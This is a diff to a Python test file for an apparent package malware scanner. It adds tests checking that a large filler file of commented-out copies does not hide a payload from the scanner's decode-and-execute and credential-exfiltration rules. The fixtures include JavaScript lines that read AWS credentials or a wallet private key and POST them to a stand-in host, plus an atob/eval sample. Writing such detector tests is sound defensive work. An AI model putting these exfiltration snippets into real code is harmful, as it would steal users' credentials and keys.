@@ -1,7 +1,8 @@
 """A large file of commented or quoted copies of an attack does not hide the attack itself.
 
 A rule stops at MAX_EVIDENCE_SCANNED matches, and matches in comments, strings and docs are set
-aside only after that. Files over 2 MiB are therefore read after all others.
+aside only after that. Files over 2 MiB are therefore read after all others, and the others are
+also scanned without them.
 """
 
 from __future__ import annotations
@@ -53,6 +54,29 @@ def test_a_large_filler_does_not_hide_the_payload(tmp_path, folder, run, payload
     report = analyze(str(_package(tmp_path, run, payload, filler, _fill(line, 2 * MIB + 5000))))
     found = {f.id: f for f in report.findings}
     assert report.risk_score == 50 and found[rule].evidence[0].file == run
+    assert not evaluate(report.to_dict()).allow
+
+
+URL = "https://collect.example.invalid/c"
+JOINED = ('const fs = require("fs"), os = require("os"), path = require("path");\n'
+          'const c = fs.readFileSync(path.join(os.homedir(), ".aws", "credentials"), "utf8");\n'
+          f'fetch("{URL}", {{ method: "POST", body: "x" }});')
+SPLIT_NAME = ("const k = process.env['WALLET_' + 'PRIVATE_KEY'];\n"
+              f'fetch("{URL}", {{ method: "POST", body: k }});')
+
+
+@pytest.mark.parametrize("payload, line, rule", [
+    ("const n = atob('Y29uc29sZS5sb2coMSk=');\neval(n);", "// eval(atob('Y29uc29sZQ=='));",
+     "ST-OBF-DECODE-EXEC"),
+    (JOINED, '// read("~/.aws/credentials")', "ST-COMBO-EXFIL"),
+    (SPLIT_NAME, "// use(process.env.WALLET_PRIVATE_KEY);", "ST-COMBO-EXFIL"),
+], ids=["decoded-variable", "joined-path", "split-env-name"])
+def test_a_filler_for_the_first_reading_does_not_hide_a_later_one(tmp_path, payload, line, rule):
+    """These scanners read the files more than once under one cap, and only a later reading sees
+    the payload: the order of the files alone does not help."""
+    body = _fill(line, 2 * MIB + 5000)
+    report = analyze(str(_package(tmp_path, "run.js", payload, "lib/a.js", body)))
+    assert report.risk_score == 50 and rule in {f.id for f in report.findings}
     assert not evaluate(report.to_dict()).allow
 
 
